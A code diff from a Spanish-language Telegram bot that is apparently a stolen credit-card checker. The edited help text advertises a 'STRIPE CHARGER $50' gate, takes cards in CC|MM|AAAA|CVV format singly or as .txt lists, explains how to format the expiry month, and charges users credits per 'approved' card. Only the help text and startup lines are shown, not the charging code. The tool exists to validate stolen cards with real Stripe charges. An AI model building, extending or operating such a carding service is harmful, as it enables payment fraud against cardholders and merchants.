     elif call.data == "btn_instrucciones":
         inst = (
             "📖 <b>GUÍA Y SISTEMA DE CRÉDITOS</b>\n\n"
-            "💳 <b>Gate Activo:</b> Stripe API\n"
+            "💳 <b>Gate Activo:</b> STRIPE CHARGER $50\n"
             "⚡ <b>Velocidad:</b> Ultra rápida por Peticiones HTTP.\n\n"
             "📌 <b>FORMATO ACEPTADO:</b>\n"
             "Puedes enviar una tarjeta o un archivo <code>.txt</code> en formato:\n"
-            "<code>CC|MM|AAAA|CVV</code>\n\n"
+            "<code>CC|MM|AAAA|CVV</code>\n"
+            "<i>(Meses 1 a 9 se envían en 1 dígito; 10, 11 y 12 se envían en 2 dígitos)</i>\n\n"
             "💡 <i>Si tus datos no están limpios, usa el botón '📌 Formato Correcto' o entra a @filtro_carbon_bot para ordenarlos automáticamente.</i>\n\n"
             "💰 <b>REGLAS DE COBRO DE CRÉDITOS:</b>\n"
             "• 🎁 <b>Bono de Bienvenida:</b> 40 créditos gratis al registrarte.\n"
-            "• ✅ <b>Éxito (SUCCESS):</b> Se cobran <b>4 créditos</b> por cada tarjeta aprobada.\n"
+            "• ✅ <b>Éxito (SUCCESS):</b> Se cobran <b>5 créditos</b> por cada tarjeta aprobada.\n"
             "• ❌ <b>Fallo (FAIL):</b> Totalmente <b>GRATIS</b> (0 créditos descontados).\n"
             "• ⏳ <b>Expiradas / Formato Inválido:</b> Se descartan automáticamente antes de procesar sin costo.\n\n"
             "🔍 <b>COMANDOS DISPONIBLES:</b>\n"
@@ -866,5 +1096,5 @@ def callback_listener(call):
 
 if __name__ == "__main__":
     threading.Thread(target=worker_principal, daemon=True, name="Worker-HTTP").start()
-    print("🤖 Bot de Telegram (Railway Ready) en marcha...")
+    print("🤖 Bot de Telegram (STRIPE CHARGER $50) en marcha...")
     bot.infinity_polling(timeout=20, long_polling_timeout=10)
